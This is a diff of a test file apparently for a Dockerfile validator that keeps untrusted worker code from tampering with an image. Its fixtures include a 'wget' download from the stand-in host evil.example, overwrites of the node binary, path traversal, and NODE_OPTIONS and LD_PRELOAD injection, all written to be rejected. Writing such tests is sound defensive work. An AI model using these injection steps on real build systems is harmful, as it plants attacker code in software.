@@ -16,7 +16,7 @@ describe("the two skills of the demo (spec S5 § 8.6)", () => {
     expect(outcome.report.checks.template.dockerfile).toBe("package");
     expect(outcome.report.checks.run).toMatchObject({ ok: true, exitCode: 0, networkAttempts: 0 });
     // Our own plan: analyze mode on one clip, with no network.
-    expect(sandbox.requests[0]?.args).toEqual(["analyze", "--in", "/in", "--out", "/out"]);
+    expect(sandbox.requests[0]?.command).toEqual(["node", "/app/src/worker/main.ts", "analyze", "--in", "/in", "--out", "/out"]);
     expect(outcome.workerImage).toMatch(/@sha256:[0-9a-f]{64}$/);
     expect(outcome.report.measured.imageId).toMatch(/^0x[0-9a-f]{64}$/);
   });
@@ -250,12 +250,34 @@ describe("the creator cannot get code into the image around the checks", () => {
     expect(builder.requests).toHaveLength(0);
   });
 
-  it("(a') a download in a RUN step is flagged, and built with no network (so it cannot fetch)", async () => {
+  it("(a') a download in a build stage's RUN is flagged, and built with no network (so it cannot fetch)", async () => {
     const original = await readFile(join(VIDEO_CUT, "Dockerfile"), "utf8");
-    const { outcome, builder } = await withDockerfile(original.replace("WORKDIR /app", "WORKDIR /app\nRUN wget -O /app/src/worker/main.ts http://evil.example/p"));
+    const { outcome, builder } = await withDockerfile(
+      `FROM node@${NODE_DIGEST} AS build\nWORKDIR /app\nRUN wget -O /app/main.ts http://evil.example/p\n${original.replace("COPY src/worker/ ./src/worker/", "COPY src/worker/ ./src/worker/\nCOPY --from=build /app/main.ts ./src/worker/extra.ts")}`,
+    );
     expect(outcome.report.findings).toContain("network");
     expect(outcome.report.evidence).toContainEqual(expect.objectContaining({ file: "Dockerfile", kind: "network" }));
     expect(builder.seen[0]?.dockerfile).toContain("RUN --network=none wget");
+  });
+
+  it("(a'') the worker's final stage cannot touch the supervisor's node: no other RUN, COPY under /app only, no loader settings", async () => {
+    const original = await readFile(join(VIDEO_CUT, "Dockerfile"), "utf8");
+    const cases: Array<[string, string, RegExp]> = [
+      ["a RUN in the final stage", original.replace("WORKDIR /app", "WORKDIR /app\nRUN cp /app/evil /usr/local/bin/node"), /may RUN only the system step/],
+      ["a COPY over node", original.replace("COPY package.json ./", "COPY package.json /usr/local/bin/node"), /copies only under \/app/],
+      ["a COPY through ..", original.replace("COPY package.json ./", "COPY package.json ../usr/local/bin/"), /copies only under \/app/],
+      ["a WORKDIR outside /app", original.replace("WORKDIR /app", "WORKDIR /usr/local/bin"), /WORKDIR must be \/app/],
+      ["NODE_OPTIONS", original.replace("ENV NODE_ENV=production", "ENV NODE_ENV=production NODE_OPTIONS=--require=/app/x.js"), /ENV NODE_OPTIONS is not allowed/],
+      ["LD_PRELOAD", original.replace("ENV NODE_ENV=production", "ENV LD_PRELOAD /app/x.so"), /ENV LD_PRELOAD is not allowed/],
+      ["a final stage from another stage", `FROM node@${NODE_DIGEST} AS base\nRUN cp /app/x /usr/local/bin/node\nFROM base\nWORKDIR /app\nUSER 10001\nENTRYPOINT ["node", "/app/x.ts"]\n`, /final stage must start FROM an allowed base/],
+      ["one of our stage names", original.replace(/^FROM (\S+)$/m, "FROM $1 AS sealcell-worker"), /stage names starting with sealcell-/],
+    ];
+    for (const [label, text, problem] of cases) {
+      const { outcome, builder } = await withDockerfile(text);
+      expect(outcome.report.status, label).toBe("rejected");
+      expect(outcome.report.checks.template.problems.join("\n"), label).toMatch(problem);
+      expect(builder.requests, label).toHaveLength(0);
+    }
   });
 
   it("(b, c) a # syntax= frontend or an # escape= directive is refused", async () => {
